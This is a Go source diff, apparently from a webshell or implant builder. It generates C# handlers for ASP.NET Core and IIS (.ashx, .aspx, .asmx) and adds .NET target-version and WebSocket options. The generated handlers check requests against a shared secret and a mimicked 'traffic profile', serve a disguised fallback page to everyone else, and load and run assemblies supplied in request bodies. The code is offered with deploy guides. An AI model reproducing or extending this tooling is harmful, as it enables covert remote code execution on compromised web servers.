@@ -9,6 +9,58 @@ import (
 
 // ==================== .NET (ASP.NET Core 8+ & IIS .ashx) ====================
 
+const (
+	DotNetTargetNet35 = "net35"
+	DotNetTargetNet45 = "net45"
+	DotNetTargetNet8  = "net8"
+
+	DotNetFlagNet45 = 0x0100
+	DotNetFlagNet8  = 0x0200
+)
+
+type DotNetOptions struct {
+	TargetVersion string `json:"target_version"`
+}
+
+func ResolveDotNetTargetVersion(profile string, opts *DotNetOptions) (string, error) {
+	prof := strings.ToLower(strings.TrimSpace(profile))
+	ver := ""
+	if opts != nil {
+		ver = strings.ToLower(strings.TrimSpace(opts.TargetVersion))
+	}
+	switch prof {
+	case "aspnet-core":
+		if ver == "" {
+			return DotNetTargetNet8, nil
+		}
+		if ver == DotNetTargetNet8 || ver == DotNetTargetNet35 {
+			return ver, nil
+		}
+		return "", fmt.Errorf("%w: target_version %q is not allowed for aspnet-core (allowed: net8, net35)", ErrInvalidInput, ver)
+	case "iis-ashx", "iis-aspx", "iis-asmx":
+		if ver == "" {
+			return DotNetTargetNet35, nil
+		}
+		if ver == DotNetTargetNet35 || ver == DotNetTargetNet45 {
+			return ver, nil
+		}
+		return "", fmt.Errorf("%w: target_version %q is not allowed for %s (allowed: net35, net45)", ErrInvalidInput, ver, prof)
+	default:
+		return "", fmt.Errorf("%w: unsupported dotnet profile %q", ErrInvalidInput, profile)
+	}
+}
+
+func DotNetTargetTier(targetVersion string) (string, uint8) {
+	switch strings.ToLower(strings.TrimSpace(targetVersion)) {
+	case DotNetTargetNet8:
+		return "net8_modern", 0x01
+	case DotNetTargetNet45:
+		return "net45_iis_ws", 0x02
+	default:
+		return "net35_baseline", 0x02
+	}
+}
+
 func formatCSharpStringArray(items []string, scriptBlock bool) string {
 	if len(items) == 0 {
 		return "new string[0]"
@@ -428,25 +480,33 @@ if (total<=%d)body=input.ToArray();
 	return parts
 }
 
-func dotnetIISProcessMethod(tp traffic.TrafficProfile, scriptBlock, duplex bool) string {
+func dotnetIISProcessMethod(tp traffic.TrafficProfile, scriptBlock, duplex, net45WebSocket bool) string {
 	parts := dotnetIISRequestPartsFor(tp, scriptBlock)
-	wireHandling := "try {outWire=ProcessFrame(wire);}catch {outWire=null;}"
+	wsGuard := ""
+	if net45WebSocket {
+		wsGuard = "if (context.IsWebSocketRequest && HandleWebSocket(context)) return;\n"
+	}
+	wireBlock := `if (wire!=null&&wire.Length>=FrameMin&&wire.Length<=WireMax)
+{
+try {outWire=ProcessFrame(wire);}catch {outWire=null;}
+}`
 	if duplex {
-		wireHandling = "if((wire[3]&0x40)!=0){byte[][]ack=new byte[1][];if(HandleDuplex(wire,ack)){if(ack[0]==null)return;outWire=ack[0];}else{WriteFallback(context);return;}}else try {outWire=ProcessFrame(wire);}catch {outWire=null;}"
+		wireBlock = `if (wire!=null&&wire.Length>=24&&wire.Length<=WireMax)
+{
+if((wire[3]&0x40)!=0){byte[][]ack=new byte[1][];if(HandleDuplex(wire,ack)){if(ack[0]==null)return;outWire=ack[0];}else if(wire.Length>=FrameMin){WriteFallback(context);return;}}
+else if(wire.Length>=FrameMin)try {outWire=ProcessFrame(wire);}catch {outWire=null;}
+}`
 	}
 	return fmt.Sprintf(`%sstatic void Process(HttpContext context)
 {
-byte[]outWire=null;
+%sbyte[]outWire=null;
 string rawCT=context.Request.ContentType??"";
 %sbool gateOk=string.Equals(context.Request.HttpMethod,CfgReqMethod,StringComparison.OrdinalIgnoreCase)&&rawCT.Split(';')[0].Trim()==%s;
 %sif (gateOk)
 {
 %s%s
 %s
-if (wire!=null&&wire.Length>=FrameMin&&wire.Length<=WireMax)
-{
 %s
-}
 }
 if (outWire!=null)
 {
@@ -456,8 +516,8 @@ return;
 if(context.Request.InputStream.CanSeek)context.Request.InputStream.Position=0;
 WriteFallback(context);
 }
-`, parts.rulesDecl, parts.pairVars, csharpQuote(canonicalMediaType(tp.Request.ContentType), scriptBlock),
-		parts.matchLoop, parts.bodyBlock, parts.selectExpr, parts.decodeLine, wireHandling)
+`, parts.rulesDecl, wsGuard, parts.pairVars, csharpQuote(canonicalMediaType(tp.Request.ContentType), scriptBlock),
+		parts.matchLoop, parts.bodyBlock, parts.selectExpr, parts.decodeLine, wireBlock)
 }
 
 func dotnetIISWriteMembers(tp traffic.TrafficProfile, scriptBlock bool) string {
@@ -480,9 +540,26 @@ byte[]fb=Bytes(%s);context.Response.Clear();context.Response.StatusCode=%d;%scon
 }
 
 func GenerateDotNetWithTrafficProfile(pskHex, keyTag, siteBaseIDHex string, tp traffic.TrafficProfile) *BuildResult {
+	res, err := GenerateDotNetWithOptions(pskHex, keyTag, siteBaseIDHex, tp, nil)
+	if err != nil {
+		panic(err)
+	}
+	return res
+}
+
+func GenerateDotNetWithOptions(pskHex, keyTag, siteBaseIDHex string, tp traffic.TrafficProfile, opts *DotNetOptions) (*BuildResult, error) {
+	targetVer, err := ResolveDotNetTargetVersion("aspnet-core", opts)
+	if err != nil {
+		return nil, err
+	}
+	modern := targetVer == DotNetTargetNet8
+	runtimeFlags := 7
+	if modern {
+		runtimeFlags |= DotNetFlagNet8
+	}
 	respPrefix, respSuffix := splitResponseTemplate(tp.Response)
 	reqCT := canonicalMediaType(tp.Request.ContentType)
-	bootstrap := dotnetBootstrapTemplateFor(7, `static AssemblyLoadContext LoadContext;`, `LoadContext=new AssemblyLoadContext("noone-connector-"+Tag,isCollectible:true);
+	bootstrap := dotnetBootstrapTemplateFor(runtimeFlags, modern, `static AssemblyLoadContext LoadContext;`, `LoadContext=new AssemblyLoadContext("noone-connector-"+Tag,isCollectible:true);
 using (MemoryStream input=new MemoryStream(raw,false))
 {
 Assembly assembly=LoadContext.LoadFromStream(input);
@@ -563,7 +640,7 @@ public static class NoOneManagementExtensions
 const string Secret=%s;
 const string SiteID=%s;
 const string Tag=%s;
-const int FrameMin=72;
+const int FrameMin=64;
 const int WireMax=%d;
 const string CfgReqMethod=%s;
 %spublic static IApplicationBuilder UseNoOneManagement(this IApplicationBuilder app){return app.Use(HandleAsync);}
@@ -574,12 +651,12 @@ bool isStream=StreamHost.IsStream(context);
 if (isStream&&await StreamHost.HandleStream(context,next))return;
 %s%s
 %s
-if (wire!=null&&wire.Length>=FrameMin&&wire.Length<=WireMax)
+if (wire!=null&&wire.Length>=24&&wire.Length<=WireMax)
 {
 byte[]outWire=null;
 byte[][]ack=new byte[1][];
 if((wire[3]&0x40)!=0){if(await StreamHost.HandleDuplex(context,wire,ack)){if(ack[0]==null)return;outWire=ack[0];}}
-else try {outWire=ProcessFrame(wire);}catch {outWire=null;}
+else if(wire.Length>=FrameMin)try {outWire=ProcessFrame(wire);}catch {outWire=null;}
 if (outWire!=null)
 {
 await WriteResponse(context,outWire);
@@ -636,12 +713,29 @@ if (!isStream&&(!string.Equals(context.Request.Method,CfgReqMethod,StringCompari
 		DeployGuide:   deployGuide,
 		RollbackGuide: rollbackGuide,
 		SHA256:        SHA256HexString(content),
-	}
+	}, nil
 }
 
 func GenerateDotNetAshxWithTrafficProfile(pskHex, keyTag, siteBaseIDHex string, tp traffic.TrafficProfile) *BuildResult {
+	res, err := GenerateDotNetAshxWithOptions(pskHex, keyTag, siteBaseIDHex, tp, nil)
+	if err != nil {
+		panic(err)
+	}
+	return res
+}
+
+func GenerateDotNetAshxWithOptions(pskHex, keyTag, siteBaseIDHex string, tp traffic.TrafficProfile, opts *DotNetOptions) (*BuildResult, error) {
+	targetVer, err := ResolveDotNetTargetVersion("iis-ashx", opts)
+	if err != nil {
+		return nil, err
+	}
+	net45 := targetVer == DotNetTargetNet45
+	runtimeFlags := 4
+	if net45 {
+		runtimeFlags |= DotNetFlagNet45
+	}
 	respPrefix, respSuffix := splitResponseTemplate(tp.Response)
-	bootstrap := dotnetBootstrapTemplateFor(4, "", `Assembly assembly=Assembly.Load(raw);
+	bootstrap := dotnetBootstrapTemplateFor(runtimeFlags, false, "", `Assembly assembly=Assembly.Load(raw);
 Type connectorType=assembly.GetType("NoOneConnector",true);
 return Activator.CreateInstance(connectorType,new object[]{Psk,Site,RuntimeFlags,new HostHook()});`, "", "")
 
@@ -656,6 +750,12 @@ return Activator.CreateInstance(connectorType,new object[]{Psk,Site,RuntimeFlags
 		"%FB_TYPE%", fbType,
 		"%FB_BODY%", QuoteScriptBlockDoubleString(tp.Response.FallbackBody),
 	).Replace(dotnetAshxHostTemplate)
+	wsUsings := ""
+	wsHelper := ""
+	if net45 {
+		wsUsings = "using System.Threading.Tasks;\nusing System.Web.WebSockets;\n"
+		wsHelper = dotnetAshxNet45WsMethod
+	}
 
 	content := fmt.Sprintf(`<%%@ WebHandler Language="C#" Class="NoOneAspNetHandler" %%>
 using System;
@@ -666,13 +766,13 @@ using System.Reflection;
 using System.Security.Cryptography;
 using System.Text;
 using System.Threading;
-using System.Web;
+%susing System.Web;
 public sealed class NoOneAspNetHandler:IHttpHandler
 {
 const string Secret=%s;
 const string SiteID=%s;
 const string Tag=%s;
-const int FrameMin=72;
+const int FrameMin=64;
 const int WireMax=%d;
 const string CfgReqMethod=%s;
 public bool IsReusable{get{return true;}}
@@ -680,15 +780,17 @@ public void ProcessRequest(HttpContext context)
 {
 Process(context);
 }
-%s
+%s%s
 %s%s%s}
 `,
+		wsUsings,
 		QuoteScriptBlockDoubleString(pskHex),
 		QuoteScriptBlockDoubleString(siteBaseIDHex),
 		QuoteScriptBlockDoubleString(keyTag),
 		traffic.MaxWireFrameBytes,
 		QuoteScriptBlockDoubleString(tp.Request.Method),
-		dotnetIISProcessMethod(tp, true, true),
+		wsHelper,
+		dotnetIISProcessMethod(tp, true, true, net45),
 		CsharpTrafficHelpersFor(tp, false),
 		ashxHost,
 		bootstrap,
@@ -708,11 +810,27 @@ Process(context);
 		DeployGuide:   deployGuide,
 		RollbackGuide: rollbackGuide,
 		SHA256:        SHA256HexString(content),
-	}
+	}, nil
 }
 
 func GenerateDotNetAspxWithTrafficProfile(pskHex, keyTag, siteBaseIDHex string, tp traffic.TrafficProfile) *BuildResult {
-	bootstrap := dotnetBootstrapTemplateFor(8, "", `Assembly assembly=Assembly.Load(raw);
+	res, err := GenerateDotNetAspxWithOptions(pskHex, keyTag, siteBaseIDHex, tp, nil)
+	if err != nil {
+		panic(err)
+	}
+	return res
+}
+
+func GenerateDotNetAspxWithOptions(pskHex, keyTag, siteBaseIDHex string, tp traffic.TrafficProfile, opts *DotNetOptions) (*BuildResult, error) {
+	targetVer, err := ResolveDotNetTargetVersion("iis-aspx", opts)
+	if err != nil {
+		return nil, err
+	}
+	runtimeFlags := 8
+	if targetVer == DotNetTargetNet45 {
+		runtimeFlags |= DotNetFlagNet45
+	}
+	bootstrap := dotnetBootstrapTemplateFor(runtimeFlags, false, "", `Assembly assembly=Assembly.Load(raw);
 Type connectorType=assembly.GetType("NoOneConnector",true);
 return Activator.CreateInstance(connectorType,new object[]{Psk,Site,RuntimeFlags,null});`, "", "")
 	content := fmt.Sprintf(`<%%@ Page Language="C#" %%>
@@ -728,7 +846,7 @@ return Activator.CreateInstance(connectorType,new object[]{Psk,Site,RuntimeFlags
 const string Secret=%s;
 const string SiteID=%s;
 const string Tag=%s;
-const int FrameMin=72;
+const int FrameMin=64;
 const int WireMax=%d;
 const string CfgReqMethod=%s;
 protected void Page_Load(object sender,EventArgs e)
@@ -746,7 +864,7 @@ context.Response.End();
 		QuoteScriptBlockDoubleString(keyTag),
 		traffic.MaxWireFrameBytes,
 		QuoteScriptBlockDoubleString(tp.Request.Method),
-		dotnetIISProcessMethod(tp, true, false),
+		dotnetIISProcessMethod(tp, true, false, false),
 		CsharpTrafficHelpersFor(tp, false),
 		dotnetIISWriteMembers(tp, true),
 		bootstrap,
@@ -765,7 +883,7 @@ context.Response.End();
 		DeployGuide:   deployGuide,
 		RollbackGuide: rollbackGuide,
 		SHA256:        SHA256HexString(content),
-	}
+	}, nil
 }
 
 func soapActionMethodAttr(tp traffic.TrafficProfile) string {
@@ -781,7 +899,23 @@ func soapActionMethodAttr(tp traffic.TrafficProfile) string {
 }
 
 func GenerateDotNetAsmxWithTrafficProfile(pskHex, keyTag, siteBaseIDHex string, tp traffic.TrafficProfile) *BuildResult {
-	bootstrap := dotnetBootstrapTemplateFor(16, "", `Assembly assembly=Assembly.Load(raw);
+	res, err := GenerateDotNetAsmxWithOptions(pskHex, keyTag, siteBaseIDHex, tp, nil)
+	if err != nil {
+		panic(err)
+	}
+	return res
+}
+
+func GenerateDotNetAsmxWithOptions(pskHex, keyTag, siteBaseIDHex string, tp traffic.TrafficProfile, opts *DotNetOptions) (*BuildResult, error) {
+	targetVer, err := ResolveDotNetTargetVersion("iis-asmx", opts)
+	if err != nil {
+		return nil, err
+	}
+	runtimeFlags := 16
+	if targetVer == DotNetTargetNet45 {
+		runtimeFlags |= DotNetFlagNet45
+	}
+	bootstrap := dotnetBootstrapTemplateFor(runtimeFlags, false, "", `Assembly assembly=Assembly.Load(raw);
 Type connectorType=assembly.GetType("NoOneConnector",true);
 return Activator.CreateInstance(connectorType,new object[]{Psk,Site,RuntimeFlags,null});`, "", "")
 	content := fmt.Sprintf(`<%%@ WebService Language="C#" Class="NoOneAsmxService" %%>
@@ -823,7 +957,7 @@ public class NoOneAsmxService : WebService
 const string Secret=%s;
 const string SiteID=%s;
 const string Tag=%s;
-const int FrameMin=72;
+const int FrameMin=64;
 const int WireMax=%d;
 const string CfgReqMethod=%s;
 %s%s%s%s
@@ -845,7 +979,7 @@ public string Execute(){ProcessCurrentRequest();return "ok";}
 		QuoteDoubleString(keyTag),
 		traffic.MaxWireFrameBytes,
 		QuoteDoubleString(tp.Request.Method),
-		dotnetIISProcessMethod(tp, false, false),
+		dotnetIISProcessMethod(tp, false, false, false),
 		CsharpTrafficHelpersFor(tp, false),
 		dotnetIISWriteMembers(tp, false),
 		bootstrap,
@@ -865,5 +999,5 @@ public string Execute(){ProcessCurrentRequest();return "ok";}
 		DeployGuide:   deployGuide,
 		RollbackGuide: rollbackGuide,
 		SHA256:        SHA256HexString(content),
-	}
+	}, nil
 }
